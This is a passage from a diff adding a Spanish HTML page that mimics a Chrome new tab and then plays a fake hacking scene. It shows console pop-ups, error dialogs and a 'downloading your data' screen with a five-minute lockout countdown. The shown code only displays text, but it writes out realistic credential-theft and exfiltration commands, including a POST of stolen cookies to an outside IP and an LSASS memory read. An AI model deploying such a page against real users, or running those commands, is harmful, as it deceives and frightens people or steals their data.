@@ -1,0 +1,1216 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Nueva pestaña</title>
+    <style>
+        * {
+            box-sizing: border-box;
+        }
+
+        html, body {
+            margin: 0;
+            padding: 0;
+            width: 100%;
+            height: 100%;
+            background-color: #202124;
+            color: #e8eaed;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            overflow: hidden;
+            user-select: none;
+        }
+
+        /* Main Chrome New Tab Layout */
+        #chrome-ui {
+            position: relative;
+            width: 100%;
+            height: 100vh;
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+        }
+
+        /* Bookmarks Bar */
+        .bookmarks-bar {
+            width: 100%;
+            background-color: #292a2d;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+            padding: 6px 12px;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            overflow: hidden;
+        }
+
+        .bookmark-item {
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            padding: 4px 10px;
+            border-radius: 9999px;
+            font-size: 12px;
+            color: #c4c7c5;
+            white-space: nowrap;
+            cursor: pointer;
+        }
+
+        .bookmark-item:hover {
+            background-color: rgba(255, 255, 255, 0.08);
+        }
+
+        .bm-icon {
+            width: 14px;
+            height: 14px;
+            border-radius: 3px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 9px;
+            font-weight: 700;
+            color: #ffffff;
+            flex-shrink: 0;
+        }
+
+        /* Top Right Header */
+        .top-header {
+            width: 100%;
+            display: flex;
+            align-items: center;
+            justify-content: flex-end;
+            gap: 16px;
+            padding: 12px 20px 0 20px;
+        }
+
+        .top-link {
+            font-size: 13px;
+            color: #e8eaed;
+            text-decoration: none;
+            padding: 4px;
+        }
+
+        .top-link:hover {
+            text-decoration: underline;
+        }
+
+        .apps-btn {
+            width: 40px;
+            height: 40px;
+            border-radius: 9999px;
+            background: transparent;
+            border: none;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+        }
+
+        .apps-btn:hover {
+            background-color: rgba(255, 255, 255, 0.1);
+        }
+
+        .avatar-circle {
+            width: 32px;
+            height: 32px;
+            border-radius: 9999px;
+            background: #10b981;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #ffffff;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        /* Center Content */
+        .center-main {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            margin-top: -40px;
+            width: 100%;
+            max-width: 720px;
+            margin-left: auto;
+            margin-right: auto;
+            padding: 0 16px;
+        }
+
+        .google-logo {
+            margin-bottom: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .google-letter {
+            display: inline-block;
+            font-size: clamp(60px, 10vw, 88px);
+            font-weight: 600;
+            letter-spacing: -2px;
+            color: #ffffff;
+            line-height: 1;
+        }
+
+        /* Realistic Dark-Mode Search Bar */
+        .search-bar {
+            width: 100%;
+            max-width: 560px;
+            height: 46px;
+            background-color: #303134;
+            border: 1px solid #5f6368;
+            border-radius: 9999px;
+            display: flex;
+            align-items: center;
+            padding: 0 18px;
+            gap: 12px;
+            box-shadow: 0 4px 14px rgba(0, 0, 0, 0.35);
+        }
+
+        .search-input {
+            flex: 1;
+            background: transparent;
+            border: none;
+            color: #e8eaed;
+            font-size: 15px;
+            outline: none;
+            min-width: 0;
+        }
+
+        .search-input::placeholder {
+            color: #9aa0a6;
+        }
+
+        /* Shortcuts Grid (8 tiles) */
+        .shortcuts-grid {
+            margin-top: 30px;
+            display: grid;
+            grid-template-columns: repeat(4, minmax(84px, 112px));
+            gap: 8px;
+            justify-items: center;
+        }
+
+        @media (max-width: 520px) {
+            .shortcuts-grid {
+                grid-template-columns: repeat(3, minmax(84px, 100px));
+            }
+            .hide-mobile {
+                display: none;
+            }
+        }
+
+        .shortcut-tile {
+            width: 100%;
+            padding: 12px 6px;
+            border-radius: 8px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 10px;
+            cursor: pointer;
+        }
+
+        .shortcut-tile:hover {
+            background-color: rgba(232, 234, 237, 0.08);
+        }
+
+        .shortcut-circle {
+            width: 48px;
+            height: 48px;
+            border-radius: 9999px;
+            background-color: #303134;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 700;
+            font-size: 19px;
+            color: #ffffff;
+        }
+
+        .shortcut-label {
+            font-size: 12px;
+            color: #e8eaed;
+            text-align: center;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+            max-width: 100%;
+        }
+
+        /* Bottom Footer */
+        .bottom-footer {
+            width: 100%;
+            display: flex;
+            justify-content: flex-end;
+            align-items: center;
+            padding: 0 20px 16px 20px;
+        }
+
+        .customize-btn {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            padding: 8px 16px;
+            border-radius: 9999px;
+            background-color: #292a2d;
+            border: 1px solid rgba(255, 255, 255, 0.14);
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.35);
+            font-size: 13px;
+            color: #8ab4f8;
+            cursor: pointer;
+        }
+
+        .customize-btn:hover {
+            background-color: #35363a;
+        }
+
+        /* Cascading Pop-ups Layer */
+        #popups-layer {
+            position: fixed;
+            inset: 0;
+            pointer-events: none;
+            z-index: 40;
+            overflow: hidden;
+        }
+
+        /* Classic Windows cmd.exe / PowerShell Window (flat 0px border-radius) */
+        .console-window {
+            position: fixed;
+            background: #0c0c0c;
+            border: 1px solid #8c8c8c;
+            border-radius: 0;
+            box-shadow: 2px 4px 12px rgba(0, 0, 0, 0.9);
+            overflow: hidden;
+            font-family: Consolas, 'Lucida Console', 'Courier New', monospace;
+            display: flex;
+            flex-direction: column;
+            pointer-events: none;
+        }
+
+        .console-window.powershell {
+            background: #012456;
+            border-color: #4b79b8;
+        }
+
+        .console-header {
+            background: #f0f0f0;
+            border-bottom: 1px solid #a0a0a0;
+            padding: 3px 6px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
+            font-size: 11px;
+            color: #000000;
+        }
+
+        .console-header.dark {
+            background: #1f1f1f;
+            border-bottom: 1px solid #444444;
+            color: #e0e0e0;
+        }
+
+        .win-controls {
+            display: inline-flex;
+            align-items: center;
+            gap: 10px;
+            font-family: 'Segoe UI', Arial, sans-serif;
+            font-size: 11px;
+            color: inherit;
+        }
+
+        .console-body {
+            padding: 6px 8px;
+            color: #c0c0c0;
+            font-size: 11.5px;
+            line-height: 1.35;
+            overflow: hidden;
+            white-space: pre-wrap;
+            word-break: break-all;
+            flex: 1;
+        }
+
+        .console-body.green {
+            color: #00aa00;
+        }
+
+        .console-body.ps-text {
+            color: #eeedf0;
+        }
+
+        /* Classic Windows System Error Dialog (flat 0px border-radius) */
+        .error-dialog {
+            position: fixed;
+            background: #f0f0f0;
+            border: 1px solid #767676;
+            border-radius: 0;
+            overflow: hidden;
+            font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
+            box-shadow: 2px 4px 14px rgba(0, 0, 0, 0.85);
+            pointer-events: none;
+            color: #000000;
+        }
+
+        .error-header {
+            background: #ffffff;
+            border-bottom: 1px solid #e1e1e1;
+            color: #000000;
+            padding: 4px 8px;
+            font-size: 12px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .error-content {
+            padding: 16px 14px 12px 14px;
+            display: flex;
+            align-items: flex-start;
+            gap: 12px;
+            background: #ffffff;
+        }
+
+        .error-icon {
+            flex-shrink: 0;
+            width: 32px;
+            height: 32px;
+        }
+
+        .error-msg {
+            margin: 0 0 4px 0;
+            font-size: 12px;
+            color: #000000;
+            line-height: 1.4;
+        }
+
+        .error-code {
+            margin: 0;
+            font-family: Consolas, 'Lucida Console', monospace;
+            font-size: 11px;
+            color: #444444;
+        }
+
+        .error-footer {
+            background: #f0f0f0;
+            border-top: 1px solid #dfdfdf;
+            padding: 8px 12px;
+            display: flex;
+            justify-content: flex-end;
+        }
+
+        .win-btn {
+            min-width: 72px;
+            padding: 3px 12px;
+            background: #e1e1e1;
+            border: 1px solid #adadad;
+            border-radius: 0;
+            font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
+            font-size: 12px;
+            color: #000000;
+            text-align: center;
+        }
+
+        /* Final Continuous Download & 5-Minute Lockout Screen */
+        #final-screen {
+            position: fixed;
+            inset: 0;
+            background-color: #050505;
+            z-index: 50;
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+            font-family: Consolas, 'Lucida Console', 'Courier New', monospace;
+        }
+
+        #final-screen.active {
+            display: flex;
+        }
+
+        .final-panel {
+            width: 100%;
+            max-width: 700px;
+            border: 1px solid #333333;
+            background: #080808;
+            padding: 24px;
+            text-align: left;
+        }
+
+        .final-meta-bar {
+            font-size: 11px;
+            color: #888888;
+            border-bottom: 1px solid #222222;
+            padding-bottom: 8px;
+            margin-bottom: 14px;
+            display: flex;
+            justify-content: space-between;
+            gap: 12px;
+        }
+
+        .final-title {
+            margin: 0 0 10px 0;
+            font-size: clamp(20px, 3.8vw, 30px);
+            font-weight: 700;
+            color: #e6e6e6;
+            letter-spacing: 0.02em;
+            line-height: 1.2;
+        }
+
+        #download-status {
+            margin: 0 0 14px 0;
+            font-size: 13px;
+            color: #b0b0b0;
+            min-height: 18px;
+            white-space: nowrap;
+            overflow: hidden;
+            text-overflow: ellipsis;
+        }
+
+        .progress-track {
+            width: 100%;
+            height: 16px;
+            background-color: #141414;
+            border: 1px solid #666666;
+            border-radius: 0;
+            overflow: hidden;
+            margin-bottom: 8px;
+        }
+
+        #download-bar {
+            height: 100%;
+            width: 0%;
+            background-color: #d0d0d0;
+            transition: width 0.08s linear;
+        }
+
+        .progress-info {
+            display: flex;
+            justify-content: space-between;
+            font-size: 12px;
+            color: #888888;
+            margin-bottom: 16px;
+        }
+
+        #download-percent {
+            color: #ffffff;
+            font-weight: 700;
+        }
+
+        #transfer-log {
+            width: 100%;
+            height: 160px;
+            background: #000000;
+            border: 1px solid #2a2a2a;
+            padding: 8px 10px;
+            font-size: 11px;
+            line-height: 1.45;
+            color: #9c9c9c;
+            overflow: hidden;
+            white-space: pre-wrap;
+            word-break: break-all;
+        }
+
+        .lockout-panel {
+            margin-top: 16px;
+            border: 1px solid #4d1e1e;
+            background: #120808;
+            padding: 14px;
+            text-align: center;
+        }
+
+        #lockout-label {
+            margin: 0 0 4px 0;
+            font-size: 12px;
+            color: #d8a3a3;
+            letter-spacing: 0.04em;
+        }
+
+        #lockout-timer {
+            font-size: clamp(30px, 5vw, 42px);
+            font-weight: 700;
+            color: #ededed;
+            letter-spacing: 0.08em;
+            line-height: 1.1;
+            margin: 6px 0;
+        }
+
+        #lockout-warning {
+            margin: 4px 0 0 0;
+            font-size: 11.5px;
+            color: #a3a3a3;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- REALISTIC DARK-MODE GOOGLE CHROME NEW TAB -->
+    <div id="chrome-ui">
+        <div>
+            <!-- Bookmarks Bar -->
+            <div class="bookmarks-bar">
+                <span data-fall="true" class="bookmark-item">
+                    <span class="bm-icon" style="background:#ea4335;">M</span>
+                    <span>Gmail</span>
+                </span>
+                <span data-fall="true" class="bookmark-item">
+                    <span class="bm-icon" style="background:#dc2626;">&#9654;</span>
+                    <span>YouTube</span>
+                </span>
+                <span data-fall="true" class="bookmark-item">
+                    <span class="bm-icon" style="background:#3b82f6;">&#9650;</span>
+                    <span>Drive</span>
+                </span>
+                <span data-fall="true" class="bookmark-item">
+                    <span class="bm-icon" style="background:#24292e;">G</span>
+                    <span>GitHub</span>
+                </span>
+                <span data-fall="true" class="bookmark-item hide-mobile">
+                    <span class="bm-icon" style="background:#f59e0b;">N</span>
+                    <span>Noticias</span>
+                </span>
+            </div>
+
+            <!-- Top-Right Links -->
+            <header class="top-header">
+                <a href="#" data-fall="true" class="top-link">Gmail</a>
+                <a href="#" data-fall="true" class="top-link">Imágenes</a>
+                <button type="button" data-fall="true" aria-label="Aplicaciones de Google" class="apps-btn">
+                    <svg width="20" height="20" fill="#e8eaed" viewBox="0 0 24 24">
+                        <path d="M6,8c1.1,0 2,-0.9 2,-2s-0.9,-2 -2,-2 -2,0.9 -2,2 0.9,2 2,2zM12,20c1.1,0 2,-0.9 2,-2s-0.9,-2 -2,-2 -2,0.9 -2,2 0.9,2 2,2zM6,20c1.1,0 2,-0.9 2,-2s-0.9,-2 -2,-2 -2,0.9 -2,2 0.9,2 2,2zM6,14c1.1,0 2,-0.9 2,-2s-0.9,-2 -2,-2 -2,0.9 -2,2 0.9,2 2,2zM12,14c1.1,0 2,-0.9 2,-2s-0.9,-2 -2,-2 -2,0.9 -2,2 0.9,2 2,2zM16,6c0,1.1 0.9,2 2,2s2,-0.9 2,-2 -0.9,-2 -2,-2 -2,0.9 -2,2zM12,8c1.1,0 2,-0.9 2,-2s-0.9,-2 -2,-2 -2,0.9 -2,2 0.9,2 2,2zM18,14c1.1,0 2,-0.9 2,-2s-0.9,-2 -2,-2 -2,0.9 -2,2 0.9,2 2,2zM18,20c1.1,0 2,-0.9 2,-2s-0.9,-2 -2,-2 -2,0.9 -2,2 0.9,2 2,2z"/>
+                    </svg>
+                </button>
+                <div data-fall="true" class="avatar-circle">U</div>
+            </header>
+        </div>
+
+        <!-- Center Main Content -->
+        <main class="center-main">
+            <!-- Google Logo (individual letter spans) -->
+            <div class="google-logo" aria-label="Google">
+                <span data-fall="true" class="google-letter">G</span>
+                <span data-fall="true" class="google-letter">o</span>
+                <span data-fall="true" class="google-letter">o</span>
+                <span data-fall="true" class="google-letter">g</span>
+                <span data-fall="true" class="google-letter">l</span>
+                <span data-fall="true" class="google-letter">e</span>
+            </div>
+
+            <!-- Dark-Mode Search Bar -->
+            <div data-fall="true" class="search-bar">
+                <svg data-fall="true" width="20" height="20" fill="#9aa0a6" viewBox="0 0 24 24" style="flex-shrink:0;">
+                    <path d="M15.5 14h-.79l-.28-.27A6.471 6.471 0 0 0 16 9.5 6.5 6.5 0 1 0 9.5 16c1.61 0 3.09-.59 4.23-1.57l.27.28v.79l5 4.99L20.49 19l-4.99-5zm-6 0C7.01 14 5 11.99 5 9.5S7.01 5 9.5 5 14 7.01 14 9.5 11.99 14 9.5 14z"/>
+                </svg>
+                <input
+                    data-fall="true"
+                    type="text"
+                    readonly
+                    placeholder="Buscar en Google o escribir una URL"
+                    class="search-input"
+                >
+                <svg data-fall="true" width="20" height="20" viewBox="0 0 24 24" style="flex-shrink:0; cursor:pointer;" aria-label="Búsqueda por voz">
+                    <path fill="#4285f4" d="M12 14c1.66 0 3-1.34 3-3V5c0-1.66-1.34-3-3-3S9 3.34 9 5v6c0 1.66 1.34 3 3 3z"/>
+                    <path fill="#34a853" d="M11 18.92V22h2v-3.08c-3.39-.49-6-3.39-6-6.92H5c0 4.07 3.06 7.44 7 7.92z"/>
+                    <path fill="#fbbc05" d="M17 12c0 2.76-2.24 5-5 5v2c3.87 0 7-3.13 7-7h-2z"/>
+                    <path fill="#ea4335" d="M12 17c-2.76 0-5-2.24-5-5H5c0 3.87 3.13 7 7 7v-2z"/>
+                </svg>
+                <svg data-fall="true" width="20" height="20" viewBox="0 0 24 24" style="flex-shrink:0; cursor:pointer;" aria-label="Google Lens">
+                    <path fill="#4285f4" d="M18 10V8c0-1.1-.9-2-2-2h-2V4h2c2.21 0 4 1.79 4 4v2h-2z"/>
+                    <path fill="#ea4335" d="M6 10H4V8c0-2.21 1.79-4 4-4h2v2H8c-1.1 0-2 .9-2 2v2z"/>
+                    <path fill="#fbbc05" d="M8 20c-2.21 0-4-1.79-4-4v-2h2v2c0 1.1.9 2 2 2h2v2H8z"/>
+                    <circle cx="12" cy="12" r="3" fill="#4285f4"/>
+                    <circle cx="17" cy="17" r="1.5" fill="#34a853"/>
+                </svg>
+            </div>
+
+            <!-- 8 Shortcut Tiles -->
+            <div class="shortcuts-grid">
+                <div class="shortcut-tile">
+                    <div data-fall="true" class="shortcut-circle">
+                        <svg width="24" height="24" viewBox="0 0 24 24">
+                            <rect x="2" y="5" width="20" height="14" rx="4" fill="#ff0000"/>
+                            <polygon points="10,9 16,12 10,15" fill="#ffffff"/>
+                        </svg>
+                    </div>
+                    <span data-fall="true" class="shortcut-label">YouTube</span>
+                </div>
+
+                <div class="shortcut-tile">
+                    <div data-fall="true" class="shortcut-circle">
+                        <svg width="24" height="24" viewBox="0 0 24 24">
+                            <path fill="#ea4335" d="M4 6h16v12H4z"/>
+                            <path fill="#ffffff" d="M4 6l8 6 8-6"/>
+                        </svg>
+                    </div>
+                    <span data-fall="true" class="shortcut-label">Gmail</span>
+                </div>
+
+                <div class="shortcut-tile">
+                    <div data-fall="true" class="shortcut-circle" style="background:#1e3a8a;">
+                        <svg width="22" height="22" viewBox="0 0 24 24">
+                            <polygon points="12,3 3,19 8,19 17,3" fill="#0f9d58"/>
+                            <polygon points="12,3 17,3 22,13 17,13" fill="#4285f4"/>
+                            <polygon points="3,19 8,19 22,13 17,13" fill="#f4b400"/>
+                        </svg>
+                    </div>
+                    <span data-fall="true" class="shortcut-label">Drive</span>
+                </div>
+
+                <div class="shortcut-tile">
+                    <div data-fall="true" class="shortcut-circle" style="background:#161b22;">
+                        <svg width="24" height="24" fill="#ffffff" viewBox="0 0 24 24">
+                            <path d="M12 2C6.48 2 2 6.58 2 12.26c0 4.53 2.87 8.37 6.84 9.73.5.1.68-.22.68-.49 0-.24-.01-.88-.01-1.73-2.78.62-3.37-1.37-3.37-1.37-.45-1.18-1.11-1.49-1.11-1.49-.91-.64.07-.63.07-.63 1 .07 1.53 1.05 1.53 1.05.89 1.56 2.34 1.11 2.91.85.09-.66.35-1.11.63-1.36-2.22-.26-4.56-1.14-4.56-5.07 0-1.12.39-2.03 1.03-2.75-.1-.26-.45-1.3.1-2.71 0 0 .84-.27 2.75 1.05A9.4 9.4 0 0 1 12 6.84c.85 0 1.71.12 2.51.34 1.91-1.32 2.75-1.05 2.75-1.05.55 1.41.2 2.45.1 2.71.64.72 1.03 1.63 1.03 2.75 0 3.94-2.34 4.8-4.57 5.06.36.32.68.94.68 1.9 0 1.37-.01 2.47-.01 2.81 0 .27.18.6.69.49A10.02 10.02 0 0 0 22 12.26C22 6.58 17.52 2 12 2z"/>
+                        </svg>
+                    </div>
+                    <span data-fall="true" class="shortcut-label">GitHub</span>
+                </div>
+
+                <div class="shortcut-tile">
+                    <div data-fall="true" class="shortcut-circle" style="background:#ff4500; font-size:18px;">r/</div>
+                    <span data-fall="true" class="shortcut-label">Reddit</span>
+                </div>
+
+                <div class="shortcut-tile">
+                    <div data-fall="true" class="shortcut-circle" style="background:#000000;">&#120143;</div>
+                    <span data-fall="true" class="shortcut-label">X</span>
+                </div>
+
+                <div class="shortcut-tile">
+                    <div data-fall="true" class="shortcut-circle" style="background:#141414; color:#e50914; font-size:22px; font-weight:800;">N</div>
+                    <span data-fall="true" class="shortcut-label">Netflix</span>
+                </div>
+
+                <div class="shortcut-tile">
+                    <div data-fall="true" class="shortcut-circle">
+                        <svg width="24" height="24" fill="#e8eaed" viewBox="0 0 24 24">
+                            <path d="M19 13h-6v6h-2v-6H5v-2h6V5h2v6h6v2z"/>
+                        </svg>
+                    </div>
+                    <span data-fall="true" class="shortcut-label">Añadir atajo</span>
+                </div>
+            </div>
+        </main>
+
+        <!-- Bottom-Right Customize Button -->
+        <footer class="bottom-footer">
+            <button type="button" data-fall="true" class="customize-btn">
+                <svg width="16" height="16" fill="#8ab4f8" viewBox="0 0 24 24">
+                    <path d="M3 17.25V21h3.75L17.81 9.94l-3.75-3.75L3 17.25zM20.71 7.04c.39-.39.39-1.02 0-1.41l-2.34-2.34a.9959.9959 0 0 0-1.41 0l-1.83 1.83 3.75 3.75 1.83-1.83z"/>
+                </svg>
+                <span>Personalizar Chrome</span>
+            </button>
+        </footer>
+    </div>
+
+    <!-- CASCADING POP-UPS LAYER -->
+    <div id="popups-layer"></div>
+
+    <!-- FINAL CONTINUOUS DOWNLOAD & 5-MINUTE LOCKOUT SCREEN -->
+    <div id="final-screen">
+        <div class="final-panel">
+            <div class="final-meta-bar">
+                <span>C:\Windows\system32\svchost.exe</span>
+                <span>PID: 4812 | SESSION: REMOTE</span>
+            </div>
+
+            <h1 class="final-title">DESCARGANDO INFORMACIÓN...</h1>
+
+            <p id="download-status">Iniciando extracción de archivos locales...</p>
+
+            <div class="progress-track">
+                <div id="download-bar"></div>
+            </div>
+
+            <div class="progress-info">
+                <span id="batch-indicator">Lote 1: Datos de navegador</span>
+                <span id="download-percent">0%</span>
+            </div>
+
+            <div id="transfer-log"></div>
+
+            <div class="lockout-panel">
+                <p id="lockout-label">BLOQUEO DEL SISTEMA EN:</p>
+                <div id="lockout-timer">05:00</div>
+                <p id="lockout-warning">El equipo se bloqueará en 5 minutos. No apague ni reinicie el sistema.</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        (function () {
+            'use strict';
+
+            let started = false;
+            let popupsStarted = false;
+            let autoTimer = null;
+            let zCounter = 100;
+
+            const consoleTemplates = [
+                {
+                    type: 'cmd',
+                    title: 'C:\\Windows\\system32\\cmd.exe',
+                    green: false,
+                    lines: [
+                        'Microsoft Windows [Versión 10.0.22631.4169]',
+                        'C:\\Users\\Admin> netstat -ano | findstr ESTABLISHED',
+                        '  TCP    192.168.1.14:52108   185.220.101.44:443   ESTABLISHED  4812',
+                        'C:\\Users\\Admin> whoami /priv',
+                        'SeDebugPrivilege         Enabled',
+                        'SeBackupPrivilege        Enabled'
+                    ]
+                },
+                {
+                    type: 'cmd',
+                    title: 'Administrador: Símbolo del sistema',
+                    green: true,
+                    lines: [
+                        'C:\\Windows\\system32> dir /s /b C:\\Users\\Admin\\Documents\\*.*',
+                        'C:\\Users\\Admin\\Documents\\passwords_backup.txt',
+                        'C:\\Users\\Admin\\Documents\\estado_cuenta_2026.pdf',
+                        'C:\\Users\\Admin\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data',
+                        'DUMP_STATUS: OK [0x00000000]',
+                        'PACKET_STREAM: ACTIVE -> 185.220.101.44:443'
+                    ]
+                },
+                {
+                    type: 'powershell',
+                    title: 'Windows PowerShell',
+                    green: false,
+                    lines: [
+                        'PS C:\\Windows\\system32> Get-Process chrome | Stop-Process -Force',
+                        'PS C:\\Windows\\system32> Copy-Item "$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\Default\\Cookies" -Dest C:\\Temp\\',
+                        'PS C:\\Windows\\system32> Compress-Archive -Path C:\\Temp\\* -DestinationPath C:\\Temp\\out.zip',
+                        'PS C:\\Windows\\system32> Invoke-WebRequest -Uri https://185.220.101.44/up -Method Post'
+                    ]
+                },
+                {
+                    type: 'cmd',
+                    title: 'C:\\Windows\\system32\\cmd.exe - dump',
+                    green: false,
+                    lines: [
+                        '0x7FF8A4120000  4D 5A 90 00 03 00 00 00  04 00 00 00 FF FF 00 00',
+                        '0x7FF8A4120010  B8 00 00 00 00 00 00 00  40 00 00 00 00 00 00 00',
+                        'Reading LSASS memory segments...',
+                        'Extracting session tokens [OK]',
+                        'Closing local handle 0x000004AC...'
+                    ]
+                }
+            ];
+
+            const errorDialogs = [
+                {
+                    title: 'svchost.exe - System Error',
+                    code: 'Error 0x80070005: Access Denied',
+                    msg: 'La aplicación no se pudo iniciar correctamente (0xc0000142). Haga clic en Aceptar para cerrarla.'
+                },
+                {
+                    title: 'chrome.exe - Error de aplicación',
+                    code: 'STATUS_ACCESS_VIOLATION (0xc0000005)',
+                    msg: 'La instrucción en 0x00007FF8A412 hizo referencia a la memoria en 0x0000000000000018.'
+                },
+                {
+                    title: 'Windows Security',
+                    code: 'ERR_POLICY_OVERRIDE_0x800704EC',
+                    msg: 'Critical Process Died. Un proceso externo ha modificado el registro del sistema.'
+                },
+                {
+                    title: 'lsass.exe - System Error',
+                    code: 'Error 0x80070005: Access Denied',
+                    msg: 'Se perdió la integridad del token de sesión local. Se forzará el volcado de credenciales.'
+                },
+                {
+                    title: 'explorer.exe - Advertencia',
+                    code: 'CODE: WIN_NET_0x4444',
+                    msg: 'No se pudo verificar la firma digital de C:\\Windows\\Temp\\svchost_upd.exe.'
+                },
+                {
+                    title: 'Sistema operativo',
+                    code: 'FATAL_ERR_0x000000EF',
+                    msg: 'Lectura no autorizada en \\Device\\HarddiskVolume3\\Users\\Admin\\.'
+                }
+            ];
+
+            const transferFiles = [
+                'C:\\Users\\Admin\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data',
+                'C:\\Users\\Admin\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Cookies',
+                'C:\\Users\\Admin\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\History',
+                'C:\\Users\\Admin\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Bookmarks',
+                'C:\\Users\\Admin\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Web Data',
+                'C:\\Users\\Admin\\Documents\\passwords_backup.txt',
+                'C:\\Users\\Admin\\Documents\\estado_cuenta_2026.pdf',
+                'C:\\Users\\Admin\\Desktop\\captura_01.png',
+                'C:\\Users\\Admin\\Desktop\\notas_privadas.docx',
+                'C:\\Users\\Admin\\Downloads\\archivo_personal.zip',
+                'C:\\Users\\Admin\\Pictures\\DCIM\\IMG_20260412.jpg',
+                'C:\\Windows\\System32\\config\\SAM',
+                'C:\\Users\\Admin\\.ssh\\id_rsa',
+                'C:\\Users\\Admin\\.ssh\\known_hosts'
+            ];
+
+            const batches = [
+                'Lote 1: Datos de navegador',
+                'Lote 2: Documentos y escritorio',
+                'Lote 3: Registros del sistema',
+                'Lote 4: Credenciales y caché de sesiones'
+            ];
+
+            function createErrorIconSvg() {
+                return '<svg class="error-icon" viewBox="0 0 32 32" aria-hidden="true">' +
+                    '<circle cx="16" cy="16" r="14" fill="#cc0000"/>' +
+                    '<path d="M11 11 L21 21 M21 11 L11 21" stroke="#ffffff" stroke-width="3" stroke-linecap="square"/>' +
+                    '</svg>';
+            }
+
+            function spawnConsolePopup(layer, idx) {
+                const tpl = consoleTemplates[idx % consoleTemplates.length];
+                const vw = window.innerWidth;
+                const vh = window.innerHeight;
+                const width = Math.min(400 + Math.floor(Math.random() * 100), vw * 0.88);
+                const height = 160 + Math.floor(Math.random() * 45);
+                const left = Math.max(4, Math.random() * Math.max(10, vw - width - 8));
+                const top = Math.max(4, Math.random() * Math.max(10, vh - height - 8));
+
+                const win = document.createElement('div');
+                win.className = 'console-window' + (tpl.type === 'powershell' ? ' powershell' : '');
+                win.style.width = width + 'px';
+                win.style.height = height + 'px';
+                win.style.left = left + 'px';
+                win.style.top = top + 'px';
+                win.style.zIndex = String(++zCounter);
+
+                const header = document.createElement('div');
+                header.className = 'console-header' + (Math.random() < 0.35 ? ' dark' : '');
+                header.innerHTML =
+                    '<span>' + tpl.title + '</span>' +
+                    '<span class="win-controls"><span>_</span><span>&#9633;</span><span>&times;</span></span>';
+
+                const body = document.createElement('div');
+                body.className = 'console-body' +
+                    (tpl.green ? ' green' : '') +
+                    (tpl.type === 'powershell' ? ' ps-text' : '');
+
+                win.appendChild(header);
+                win.appendChild(body);
+                layer.appendChild(win);
+
+                let lineIdx = 0;
+                let charIdx = 0;
+                const lines = tpl.lines;
+
+                const typeTimer = setInterval(function () {
+                    if (lineIdx >= lines.length) {
+                        clearInterval(typeTimer);
+                        return;
+                    }
+                    const currentLine = lines[lineIdx];
+                    body.textContent += currentLine[charIdx];
+                    charIdx++;
+                    if (charIdx >= currentLine.length) {
+                        body.textContent += '\n';
+                        lineIdx++;
+                        charIdx = 0;
+                    }
+                }, 14);
+            }
+
+            function spawnErrorDialog(layer, idx) {
+                const cfg = errorDialogs[idx % errorDialogs.length];
+                const vw = window.innerWidth;
+                const vh = window.innerHeight;
+                const width = Math.min(340 + Math.floor(Math.random() * 60), vw * 0.86);
+                const left = Math.max(6, Math.random() * Math.max(10, vw - width - 12));
+                const top = Math.max(6, Math.random() * Math.max(10, vh - 165));
+
+                const box = document.createElement('div');
+                box.className = 'error-dialog';
+                box.style.width = width + 'px';
+                box.style.left = left + 'px';
+                box.style.top = top + 'px';
+                box.style.zIndex = String(++zCounter);
+
+                box.innerHTML =
+                    '<div class="error-header">' +
+                        '<span>' + cfg.title + '</span>' +
+                        '<span class="win-controls"><span>&times;</span></span>' +
+                    '</div>' +
+                    '<div class="error-content">' +
+                        createErrorIconSvg() +
+                        '<div>' +
+                            '<p class="error-msg">' + cfg.msg + '</p>' +
+                            '<p class="error-code">' + cfg.code + '</p>' +
+                        '</div>' +
+                    '</div>' +
+                    '<div class="error-footer">' +
+                        '<div class="win-btn">Aceptar</div>' +
+                    '</div>';
+
+                layer.appendChild(box);
+            }
+
+            function startFinalScreen() {
+                const finalScreen = document.getElementById('final-screen');
+                const downloadBar = document.getElementById('download-bar');
+                const downloadPercent = document.getElementById('download-percent');
+                const downloadStatus = document.getElementById('download-status');
+                const batchIndicator = document.getElementById('batch-indicator');
+                const transferLog = document.getElementById('transfer-log');
+                const lockoutTimerEl = document.getElementById('lockout-timer');
+                const lockoutLabelEl = document.getElementById('lockout-label');
+                const lockoutWarningEl = document.getElementById('lockout-warning');
+
+                if (!finalScreen) return;
+                finalScreen.classList.add('active');
+
+                let progress = 0;
+                let batchIdx = 0;
+                let fileIdx = 0;
+                let locked = false;
+
+                if (batchIndicator) {
+                    batchIndicator.textContent = batches[0];
+                }
+
+                // Continuous simulated download loop
+                const downloadTimer = setInterval(function () {
+                    if (locked) {
+                        clearInterval(downloadTimer);
+                        return;
+                    }
+
